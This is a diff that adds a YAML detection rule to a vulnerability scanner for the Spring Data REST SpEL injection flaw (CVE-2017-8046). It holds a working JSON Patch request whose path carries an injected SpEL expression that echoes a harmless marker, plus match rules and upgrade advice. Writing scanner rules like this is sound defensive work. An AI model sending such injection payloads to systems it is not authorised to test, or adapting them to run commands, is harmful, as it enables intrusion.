@@ -1,0 +1,67 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv4-spring-datarest-spel-rce
+CVEId: CVE-2017-8046
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: PATCH
+    Url: /customers/1
+    Headers: 'Content-Type: application/json-patch+json'
+    PostData: '[{"op":"replace","path":"new java.lang.String(new byte[]{116,115,55,102,51,97,57,99,50,101,56,98,49,100,52,112,54})/lastname","value":"p6"}]'
+    AdditionalParams: ''
+    Remark: JSON Patch path 前缀被 SpEL 求值，回传错误信息回显探测标记（无命令执行）
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: ts7f3a9c2e8b1d4p6
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-94
+CvssScore: '9.8'
+Fingerprint: ''
+Lang: [java]
+Tags: [rce]
+TagStatus: auto
+TagSource: auto
+CvssVector: ''
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Spring Data REST PATCH path SpEL 表达式注入代码执行漏洞 CVE-2017-8046
+    Description: |
+      Spring Data REST 的 JSON Patch 请求中，path 属性作为 SpEL 表达式被求值，
+      攻击者可在 path 前缀注入任意表达式实现远程代码执行。
+      判定依据：本探测版不执行任何命令，path 前缀构造为返回固定标记
+      ts7f3a9c2e8b1d4p6 的 SpEL 表达式；当 path 求值失败产生 400/500 错误时，
+      错误响应会携带被求值出的标记串，只有 SpEL 被真实解析才会回显，误报率低。
+      已知边界：需要目标存在可访问的 Spring Data REST 资源端点（POC 以
+      /customers/1 为例，其它资源名不同则需替换路径）。
+    Solution: |
+      升级 Spring Data REST 至 2.5.12/2.6.12/3.0RC1 及以上版本
+      （Spring Framework 5.0.5/4.3.15 对应修复版本）。
+  en:
+    Name: Spring Data REST PATCH path SpEL Injection RCE CVE-2017-8046
+    Description: |
+      In Spring Data REST JSON Patch requests, the path property is evaluated
+      as a SpEL expression, allowing remote code execution via a crafted
+      prefix.
+      Detection: this probe does not execute any command - the path prefix
+      evaluates to the fixed marker ts7f3a9c2e8b1d4p6; the resulting 400/500
+      error echoes the evaluated marker only when SpEL is truly parsed, low
+      false positive.
+      Known limitation: requires an accessible Spring Data REST resource
+      endpoint (/customers/1 used as example).
+    Solution: |
+      Upgrade Spring Data REST to 2.5.12/2.6.12/3.0RC1 or later
+      (with Spring Framework 5.0.5/4.3.15).
